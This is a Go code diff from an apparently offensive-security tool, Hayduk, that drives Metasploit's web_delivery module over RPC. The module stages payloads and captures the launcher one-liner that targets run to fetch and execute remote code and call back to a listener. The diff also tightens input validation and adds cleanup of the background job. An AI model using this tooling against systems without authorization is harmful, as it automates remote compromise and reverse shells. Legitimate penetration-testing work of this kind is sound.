@@ -7,43 +7,45 @@ import (
 	"regexp"
 	"strconv"
 	"strings"
+	"time"
 
-	"github.com/jolovicdev/go-msf/v2"
+	"github.com/jolovicdev/hayduk/internal/msfrpc"
 	"github.com/jolovicdev/hayduk/internal/protocol"
 )
 
-// webDeliveryTargets maps the launcher platforms Hayduk offers onto the
-// module's target indices (exploit/multi/script/web_delivery).
+// Target indices for exploit/multi/script/web_delivery.
 var webDeliveryTargets = map[string]int{
-	"python":   0,
-	"php":      1,
-	"psh":      2,
-	"regsvr32": 3,
-	"linux":    7,
-	"osx":      8,
+	"python": 0, "php": 1, "psh": 2, "regsvr32": 3, "linux": 7, "osx": 8,
 }
 
 var (
-	webDeliveryJobRe = regexp.MustCompile(`background job (\d+)`)
-	webDeliveryURLRe = regexp.MustCompile(`Using URL: (\S+)`)
+	webDeliveryJobRe     = regexp.MustCompile(`background job (\d+)`)
+	webDeliveryURLRe     = regexp.MustCompile(`Using URL: (\S+)`)
+	webDeliveryPayloadRe = regexp.MustCompile(`^[a-z0-9_]+(?:/[a-z0-9_]+)+$`)
+	webDeliveryIfaceRe   = regexp.MustCompile(`^[A-Za-z0-9][A-Za-z0-9_.:-]*$`)
 )
 
-// webDelivery starts the script delivery server as a background job through
-// a utility console and captures the one-liner the module itself prints.
-// Templating that launcher here would drift from the framework (the PSH
-// targets carry AMSI bypass and encoded-command machinery); the module's own
-// output is the source of truth for every installed version.
-func (e *Engine) webDelivery(ctx context.Context, rpc gomsf.RPCCaller, operator, ws string, p protocol.WebDeliveryParams) (json.RawMessage, *protocol.ErrorBody) {
-	target, ok := webDeliveryTargets[strings.ToLower(strings.TrimSpace(p.Target))]
+func validWebDeliveryHost(host string) bool {
+	return validHostToken(host) || (len(host) <= 253 && !strings.HasPrefix(host, "-") && webDeliveryIfaceRe.MatchString(host))
+}
+
+func isStatusLine(trimmed string) bool {
+	return len(trimmed) >= 3 && trimmed[0] == '[' && trimmed[2] == ']' && strings.IndexByte("*+-!", trimmed[1]) >= 0
+}
+
+func (e *Engine) webDelivery(ctx context.Context, rpc msfrpc.RPCCaller, operator, ws string, p protocol.WebDeliveryParams) (json.RawMessage, *protocol.ErrorBody) {
+	targetName := strings.ToLower(strings.TrimSpace(p.Target))
+	target, ok := webDeliveryTargets[targetName]
 	if !ok {
 		return nil, badParam("target must be python, php, psh, regsvr32, linux, or osx")
 	}
-	if p.Payload == "" || strings.ContainsAny(p.Payload, " \t\r\n'\"\\") {
+	payloadName := strings.TrimSpace(p.Payload)
+	if !webDeliveryPayloadRe.MatchString(payloadName) {
 		return nil, badParam("invalid payload name")
 	}
 	lhost := strings.TrimSpace(p.Lhost)
-	if lhost == "" || strings.ContainsAny(lhost, "\r\n") {
-		return nil, badParam("lhost is required")
+	if !validWebDeliveryHost(lhost) {
+		return nil, badParam("invalid lhost")
 	}
 	if !validPort(p.Lport) {
 		return nil, badParam("lport must be between 1 and 65535")
@@ -59,83 +61,90 @@ func (e *Engine) webDelivery(ctx context.Context, rpc gomsf.RPCCaller, operator,
 	if srvHost == "" {
 		srvHost = lhost
 	}
-	if strings.ContainsAny(srvHost, "\r\n") {
+	if !validWebDeliveryHost(srvHost) {
 		return nil, badParam("invalid srvHost")
 	}
-	uriPath := randomName()
 	lines := []string{
 		"use exploit/multi/script/web_delivery",
-		"set PAYLOAD " + consoleArg(p.Payload),
+		"set PAYLOAD " + consoleArg(payloadName),
 		"set LHOST " + consoleArg(lhost),
 		fmt.Sprintf("set LPORT %d", p.Lport),
-		// SRVHOST names the address the printed one-liner points at; left at
-		// 0.0.0.0 the launcher would carry an address no target can dial.
 		"set SRVHOST " + consoleArg(srvHost),
 		fmt.Sprintf("set SRVPORT %d", srvPort),
-		"set URIPATH " + uriPath,
+		"set URIPATH " + randomName(),
 		fmt.Sprintf("set TARGET %d", target),
 		"exploit -j",
 	}
 	out, err := e.lockedUtilityConsoleUntil(ctx, rpc, lines, webDeliverySettled)
+	jobID := -1
+	if m := webDeliveryJobRe.FindStringSubmatch(out); m != nil {
+		if id, convErr := strconv.Atoi(m[1]); convErr == nil {
+			jobID = id
+		}
+	}
+	stopStartedJob := func() {
+		if jobID >= 0 {
+			sctx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
+			defer cancel()
+			_ = msfrpc.StopJob(sctx, rpc, strconv.Itoa(jobID))
+		}
+	}
 	if err != nil {
+		stopStartedJob()
 		return nil, mapErr(err)
+	}
+	if hasErrorLine(out) {
+		stopStartedJob()
+		return nil, &protocol.ErrorBody{Code: protocol.CodeInternal, Message: "web delivery failed: " + errorLine(out)}
 	}
 	command := webDeliveryCommand(out)
 	if command == "" {
-		return nil, &protocol.ErrorBody{Code: protocol.CodeInternal,
-			Message: "web delivery produced no launcher command: " + errorLine(out)}
-	}
-	jobID := 0
-	if m := webDeliveryJobRe.FindStringSubmatch(out); m != nil {
-		jobID, _ = strconv.Atoi(m[1])
+		stopStartedJob()
+		return nil, &protocol.ErrorBody{Code: protocol.CodeInternal, Message: "web delivery produced no launcher command: " + errorLine(out)}
 	}
 	url := ""
 	if m := webDeliveryURLRe.FindStringSubmatch(out); m != nil {
 		url = m[1]
 	}
-	e.registerListener(operator, jobID, p.Payload, map[string]interface{}{"LHOST": lhost, "LPORT": p.Lport})
-	e.eventfOpIn(ws, operator, protocol.LevelSuccess, "web delivery (%s) serving %s as job %d", p.Target, url, jobID)
-	return mustJSON(protocol.WebDeliveryPayload{JobID: jobID, URL: url, Command: command, Target: p.Target}), nil
+	if jobID >= 0 {
+		e.registerListener(operator, jobID, payloadName, map[string]interface{}{"LHOST": lhost, "LPORT": p.Lport})
+		e.eventfOpIn(ws, operator, protocol.LevelSuccess, "web delivery (%s) serving %s as job %d", targetName, url, jobID)
+	} else {
+		e.eventfOpIn(ws, operator, protocol.LevelWarn, "web delivery (%s) serving %s (job id unknown)", targetName, url)
+	}
+	return mustJSON(protocol.WebDeliveryPayload{JobID: jobID, URL: url, Command: command, Target: targetName}), nil
 }
 
-// webDeliverySettled reports whether the background exploit -j job has printed
-// either its complete launcher line or a fatal error.
+// webDeliveryCommandLine finds the first non-empty, non-status line after the launcher banner.
+func webDeliveryCommandLine(out string) (cmd string, terminated bool) {
+	idx := strings.Index(out, "Run the following command on the target machine")
+	if idx < 0 {
+		return "", false
+	}
+	nl := strings.IndexByte(out[idx:], '\n')
+	if nl < 0 {
+		return "", false
+	}
+	for _, line := range strings.SplitAfter(out[idx+nl+1:], "\n") {
+		if trimmed := strings.TrimSpace(line); trimmed != "" && !isStatusLine(trimmed) {
+			return trimmed, strings.HasSuffix(line, "\n")
+		}
+	}
+	return "", false
+}
+
 func webDeliverySettled(out string) bool {
 	if hasErrorLine(out) {
 		return true
 	}
-	idx := strings.Index(out, "Run the following command on the target machine")
-	if idx < 0 {
+	if !webDeliveryJobRe.MatchString(out) {
 		return false
 	}
-	rest := out[idx:]
-	nl := strings.IndexByte(rest, '\n')
-	if nl < 0 {
-		return false
-	}
-	// Require a newline after the launcher line so a partial read cannot
-	// truncate the command.
-	for _, line := range strings.SplitAfter(rest[nl+1:], "\n") {
-		if strings.TrimSpace(line) != "" {
-			return strings.HasSuffix(line, "\n")
-		}
-	}
-	return false
+	_, terminated := webDeliveryCommandLine(out)
+	return terminated
 }
 
-// webDeliveryCommand returns the first non-empty line after the module's
-// "Run the following command on the target machine:" banner.
 func webDeliveryCommand(out string) string {
-	lines := strings.Split(out, "\n")
-	for i, line := range lines {
-		if !strings.Contains(line, "Run the following command on the target machine") {
-			continue
-		}
-		for _, next := range lines[i+1:] {
-			if trimmed := strings.TrimSpace(next); trimmed != "" {
-				return trimmed
-			}
-		}
-	}
-	return ""
+	cmd, _ := webDeliveryCommandLine(out)
+	return cmd
 }
